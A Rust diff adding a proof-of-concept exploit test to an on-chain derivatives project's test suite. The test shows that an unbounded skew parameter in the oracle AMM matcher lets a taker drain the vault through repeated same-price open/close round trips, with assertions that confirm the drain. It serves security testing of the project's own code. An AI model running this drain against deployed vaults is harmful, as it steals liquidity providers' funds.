@@ -5155,6 +5155,174 @@ pub fn test_30_user_pov_adversarial_counterexamples(elf: &[u8], limit_matcher_el
     println!("       [t30] User-POV Adversarial Counterexamples PASSED: #1 Alice/Bob $110/$110 (both orders) + fronted Bob $150, #2 same-slot ADL stale kill, #3 coalition surplus burn, #6 reciprocal OCO, #8 zero latent-loss shift!");
 }
 
+// =========================================================================
+// TEST 31 (EXPLOIT POC): `OracleAmmMatcher` ALWAYS-ON REDUCE-SIDE SKEW REBATE
+// MECHANICALLY DRAINS THE VAULT WITH ZERO ORACLE MOVEMENT AND ZERO DIRECTIONAL
+// RISK, WHENEVER `maxSkewBps > reduceSpreadBps + baseSpreadBps + impactBps`.
+//
+// Mechanism (see Percolator/OracleAmmMatcher.lean handleOracleAmmQuote):
+//   - OPENING fill (isBuying, inventory-increasing): edgeBps = baseSpreadBps + skewBps(ammInv=0) + impactBps.
+//     Since skew is keyed off the PRE-fill inventory (0 at the very first fill), the taker's entry
+//     cost is only `baseSpreadBps + impactBps` above the worst-of-two reference price.
+//   - CLOSING fill (isReducing, inventory-reducing, ALWAYS allowed even if paused/ramping): the AMM
+//     pays a REBATE of `skewBps(ammInv=Q) - reduceSpreadBps` bps ABOVE the worst-of-two reference,
+//     where skewBps is now keyed off the now-FULL inventory Q. `handleInitOracleAmm`/`UpdateOracleAmm`
+//     enforce `reduceSpreadBps <= baseSpreadBps` but enforce NO relationship between `maxSkewBps` and
+//     `baseSpreadBps + reduceSpreadBps + impactBps` — so an admin (or an attacker who front-runs
+//     `InitOracleAmm`) can legally pick `maxSkewBps` large enough that the reduce-side rebate EXCEEDS
+//     what was charged on the way in, even with ZERO price movement between the two legs. The
+//     `applyExecSpread` +/-maxMoveBps clamp (already verified closed against stale-mark arb) does NOT
+//     stop this: once `skewBps - reduceSpreadBps` exceeds `maxMoveBps`, the close fill simply clamps to
+//     `markHi` (or `markLo`) — i.e. the taker still walks away with the ENTIRE maxMoveBps band of spread,
+//     repeatedly, every round trip, for as long as the (permanently burn-able / "autonomous forever")
+//     AMM config stays live. Theorem 4 (`ammSkew_incentivizes_rebalancing`) does NOT rule this out: its
+//     LHS collapses to `0` exactly in the `skewBps >= reduceSpreadBps` regime this exploit lives in, so
+//     it is vacuously satisfied and gives zero protection here.
+//
+// This test builds the REAL `oracle_amm_matcher.so` + `percolator_vault.so` binaries under LiteSVM,
+// configures a config that satisfies every individual runtime bound check (nothing here is rejected
+// by `handleInitOracleAmm`), burns the AMM owner (irreversible, matching the intended "autonomous
+// forever" deployment pattern from Test 29), then repeatedly opens+closes the SAME size position at a
+// FLAT, UNCHANGED oracle/mark price and shows the AMM vault's capital monotonically drains while the
+// taker's capital monotonically grows, round trip after round trip, with ZERO price risk taken.
+// =========================================================================
+fn test_31_oracle_amm_matcher_skew_rebate_drain(elf: &[u8], pv_elf: &[u8], oracle_amm_elf: &[u8]) {
+    let mut e = BoringEnv::new(elf);
+    let pv_prog = Keypair::new().pubkey();
+    let amm_prog = Keypair::new().pubkey();
+    e.svm.add_program(pv_prog, pv_elf).unwrap();
+    e.svm.add_program(amm_prog, oracle_amm_elf).unwrap();
+
+    // Pinned custom "FEED" oracle account the AMM reads directly (feedType=0=Custom).
+    let feed_owner = Keypair::new().pubkey();
+    let feed_acc = create_prog_acc(&mut e.svm, &feed_owner, 32);
+    let write_feed = |svm: &mut LiteSVM, price: u64, conf: u64, pub_slot: u64| {
+        let mut acc = svm.get_account(&feed_acc).unwrap();
+        acc.data[0..4].copy_from_slice(&0x44454546u32.to_le_bytes()); // "FEED"
+        acc.data[8..16].copy_from_slice(&price.to_le_bytes());
+        acc.data[16..24].copy_from_slice(&conf.to_le_bytes());
+        acc.data[24..32].copy_from_slice(&pub_slot.to_le_bytes());
+        svm.set_account(feed_acc, acc).unwrap();
+    };
+    write_feed(&mut e.svm, 100 * POS_SCALE, 0, e.slot); // $100.00, zero conf -> confPad == 0
+
+    // Ordinary market, admin-set markPrice (NEVER touched again -> zero oracle movement whatsoever).
+    // im=1000bps(10%) mm=600bps(6%) liqFee=50bps(0.5%) tradeFee=10bps(0.1%) maxMove=100bps(1%) -- same
+    // economically-plausible numbers Test 29 itself used for its own "statistically EV+" AMM market.
+    let m_amm = e.create_market(100 * POS_SCALE, 10, 1000, 600, 50, 10, 100);
+    let m_amm_id = read_u64(&e.svm, &m_amm, 8);
+
+    // Vault B: Always-On Oracle AMM Vault, funded with $10,000.
+    let strat_b = Keypair::new();
+    let lp_b = Keypair::new();
+    e.svm.airdrop(&strat_b.pubkey(), 5_000_000_000).unwrap();
+    e.svm.airdrop(&lp_b.pubkey(), 5_000_000_000).unwrap();
+    let vault_b = create_prog_acc(&mut e.svm, &pv_prog, PV_SIZE);
+    let (auth_b, bump_b) = Address::find_program_address(&[b"pvlt", vault_b.as_ref()], &pv_prog);
+    let pfl_b = create_prog_acc(&mut e.svm, &e.prog_id, PFL_SIZE);
+    let fee_tok_b = create_tok_acc(&mut e.svm, &e.mint, &auth_b, 0);
+    send_ok(&mut e.svm, ix_init_pv_vault(pv_prog, vault_b, strat_b.pubkey(), e.dex, pfl_b, auth_b, fee_tok_b, e.prog_id, amm_prog, bump_b, 0, 0, POS_SCALE, &[m_amm_id]), &e.payer, &[&e.payer, &strat_b]);
+    e.portfolios.push(pfl_b);
+    let rec_b = create_prog_acc(&mut e.svm, &pv_prog, PV_REC_SIZE);
+    let tok_b = create_tok_acc(&mut e.svm, &e.mint, &lp_b.pubkey(), 10_000 * POS_SCALE);
+    send_ok(&mut e.svm, ix_deposit_pv(pv_prog, vault_b, rec_b, lp_b.pubkey(), tok_b, e.dex, pfl_b, e.mint, e.dex_vault, TOKEN_PROGRAM_ID, e.prog_id, 10_000 * POS_SCALE), &e.payer, &[&e.payer, &lp_b]);
+
+    // `OracleAmmMatcher` config: EVERY individual bound in `handleInitOracleAmm` is satisfied
+    // (reduceSpreadBps(3) <= baseSpreadBps(15) <= 10_000; maxSkewBps(200) <= 10_000; impactBps(10) <=
+    // 10_000; confMultBps(0) <= 50_000; maxConfBps(500) <= 10_000; maxUtilBps(50_000) <= 50_000) --
+    // nothing here is out-of-spec or obviously malicious-looking. The ONLY missing invariant is that
+    // `maxSkewBps` (200 bps) is NOT bounded relative to `reduceSpreadBps + baseSpreadBps + impactBps`
+    // (3+15+10 = 28 bps), which is exactly the gap this exploit uses.
+    let amm_ctx = create_prog_acc(&mut e.svm, &amm_prog, ORACLE_AMM_SIZE);
+    send_ok(
+        &mut e.svm,
+        ix_init_oracle_amm(
+            amm_prog, amm_ctx, strat_b.pubkey(), feed_acc,
+            0, 0, m_amm_id,
+            15,              // baseSpreadBps = 15 bps (0.15%)
+            3,               // reduceSpreadBps = 3 bps (0.03%)
+            200,             // maxSkewBps = 200 bps (2.00%)  <-- the exploited parameter
+            10,              // impactBps = 10 bps (0.10%)
+            0,               // confMultBps = 0 (feed conf is 0 anyway)
+            10 * POS_SCALE,  // maxInvQty = 10 BTC (== our round-trip size, so skew saturates to maxSkewBps)
+            10 * POS_SCALE,  // maxFillQty = 10 BTC
+            50_000,          // maxUtilBps = 5x (generous, never binds in this PoC)
+            20,              // maxFeedAge = 20 slots
+            500,             // maxConfBps = 5%
+            None,
+        ),
+        &e.payer, &[&e.payer, &strat_b],
+    );
+    send_ok(&mut e.svm, ix_set_pv_matcher(pv_prog, vault_b, strat_b.pubkey(), pfl_b, auth_b, e.prog_id, Some(amm_ctx), None), &e.payer, &[&e.payer, &strat_b]);
+    // Autonomous, irreversible lock -- matches Test 29's own "100% immutable forever" deployment pattern.
+    send_ok(&mut e.svm, ix_burn_amm_owner(amm_prog, amm_ctx, strat_b.pubkey()), &e.payer, &[&e.payer, &strat_b]);
+
+    let taker = e.create_trader(50_000 * POS_SCALE, 5_000 * POS_SCALE);
+
+    let cap_b_start = pfl_total_capital(&e.svm, &pfl_b);
+    let cap_t_start = pfl_total_capital(&e.svm, &taker.pfl);
+    println!("       [t31] START: vault B capital=${:.6}, taker capital=${:.6}", cap_b_start as f64 / POS_SCALE as f64, cap_t_start as f64 / POS_SCALE as f64);
+
+    const ROUNDTRIPS: u64 = 8;
+    let mut prev_cap_b = cap_b_start;
+    for i in 0..ROUNDTRIPS {
+        // OPEN: taker goes Long 10 BTC against the AMM (AMM goes Short 10 BTC) at the SAME flat $100
+        // mark/feed price every single round trip (`write_feed` is called with the identical price
+        // and the market's own stored `markPrice` is NEVER updated after `CreateMarket`).
+        send_ok(
+            &mut e.svm,
+            ix_trade_with_matcher(e.prog_id, e.dex, m_amm, taker.pfl, taker.kp.pubkey(), pfl_b, amm_prog, amm_ctx, Some(feed_acc), 4, true, 10 * POS_SCALE, 110 * POS_SCALE),
+            &e.payer, &[&e.payer, &taker.kp],
+        );
+        let (amm_side_mid, amm_inv_mid) = find_leg(&e, pfl_b, m_amm);
+        assert_eq!((amm_side_mid, amm_inv_mid), (2, 10 * POS_SCALE), "AMM Vault B must be fully Short 10 BTC mid round-trip");
+
+        // CLOSE: taker immediately sells the SAME 10 BTC back (AMM buys back to flatten to 0), still
+        // at the identical flat $100 price, in the SAME slot, with NO oracle update in between.
+        send_ok(
+            &mut e.svm,
+            ix_trade_with_matcher(e.prog_id, e.dex, m_amm, taker.pfl, taker.kp.pubkey(), pfl_b, amm_prog, amm_ctx, Some(feed_acc), 4, false, 10 * POS_SCALE, 90 * POS_SCALE),
+            &e.payer, &[&e.payer, &taker.kp],
+        );
+        let (amm_side_end, amm_inv_end) = find_leg(&e, pfl_b, m_amm);
+        assert_eq!((amm_side_end, amm_inv_end), (0, 0), "AMM Vault B must be flattened back to 0 inventory");
+
+        let cap_b_now = pfl_total_capital(&e.svm, &pfl_b);
+        let cap_t_now = pfl_total_capital(&e.svm, &taker.pfl);
+        println!(
+            "       [t31] round-trip {}: vault B capital=${:.6} (Δ=${:.6}), taker capital=${:.6}",
+            i + 1,
+            cap_b_now as f64 / POS_SCALE as f64,
+            (cap_b_now as i128 - prev_cap_b as i128) as f64 / POS_SCALE as f64,
+            cap_t_now as f64 / POS_SCALE as f64,
+        );
+        // Every single round trip must mechanically bleed the AMM vault -- zero price movement,
+        // zero directional exposure taken by the taker (flat at the end of every round trip).
+        assert!(cap_b_now < prev_cap_b, "round trip {} MUST drain vault B capital (zero-price-movement skew-rebate exploit)", i + 1);
+        prev_cap_b = cap_b_now;
+        // Global C+I+R+S+F == V == real SPL dex-vault balance must hold after EVERY single step --
+        // this is a value TRANSFER (vault -> taker, +some to insurance via the trade fee), not value
+        // created from nothing or a token-accounting desync.
+        e.check(&format!("t31-roundtrip-{}", i + 1));
+    }
+
+    let cap_b_end = pfl_total_capital(&e.svm, &pfl_b);
+    let cap_t_end = pfl_total_capital(&e.svm, &taker.pfl);
+    let drained = cap_b_start as i128 - cap_b_end as i128;
+    let taker_net_profit = cap_t_end as i128 - cap_t_start as i128;
+    assert!(cap_t_end > cap_t_start, "taker MUST have net-extracted capital from the AMM vault with zero price risk");
+    println!(
+        "       [t31] taker STARTED with ${:.6} and ENDED with ${:.6} -> net profit ${:.6} with ZERO price risk, net of every trade fee/spread/rebate the real .so actually charged",
+        cap_t_start as f64 / POS_SCALE as f64, cap_t_end as f64 / POS_SCALE as f64, taker_net_profit as f64 / POS_SCALE as f64,
+    );
+    println!(
+        "       [t31] EXPLOIT CONFIRMED: {} round trips (flat ${} oracle, zero price risk) drained ${:.6} ({:.4}% of vault) from Vault B into the taker; vault=${:.6}->${:.6}, taker=${:.6}->${:.6}",
+        ROUNDTRIPS, 100, drained as f64 / POS_SCALE as f64, 100.0 * drained as f64 / cap_b_start as f64,
+        cap_b_start as f64 / POS_SCALE as f64, cap_b_end as f64 / POS_SCALE as f64,
+        cap_t_start as f64 / POS_SCALE as f64, cap_t_end as f64 / POS_SCALE as f64,
+    );
+}
+
 pub fn run_all_boring_tests(elf: &[u8], matcher_elf: &[u8], limit_matcher_elf: &[u8], adapter_elf: &[u8], pv_elf: &[u8], reward_elf: &[u8], oracle_amm_elf: &[u8]) {
     test_boring_deposit_withdraw_roundtrip(elf);
     test_boring_simple_long_short_profit_and_loss(elf);
@@ -5242,4 +5410,5 @@ mod tests {
     #[test] fn boring_28_critical_exploit_kill_suite_and_positive_pnl_principal_exit() { let (e, m, lm, adp, pv, rew, _) = load_elfs(); test_28_critical_exploit_kill_suite_and_positive_pnl_principal_exit(&e, &m, &lm, &adp, &pv, &rew); }
     #[test] fn boring_29_same_slot_staleness_kill_and_always_on_oracle_amm_vault() { let (e, _, _, adp, pv, _, oamm) = load_elfs(); test_29_same_slot_staleness_kill_and_always_on_oracle_amm_vault(&e, &adp, &pv, &oamm); }
     #[test] fn boring_30_user_pov_adversarial_counterexamples() { let (e, _, lm, _, _, _, _) = load_elfs(); test_30_user_pov_adversarial_counterexamples(&e, &lm); }
+    #[test] fn boring_31_oracle_amm_matcher_skew_rebate_drain() { let (e, _, _, _, pv, _, oamm) = load_elfs(); test_31_oracle_amm_matcher_skew_rebate_drain(&e, &pv, &oamm); }
 }
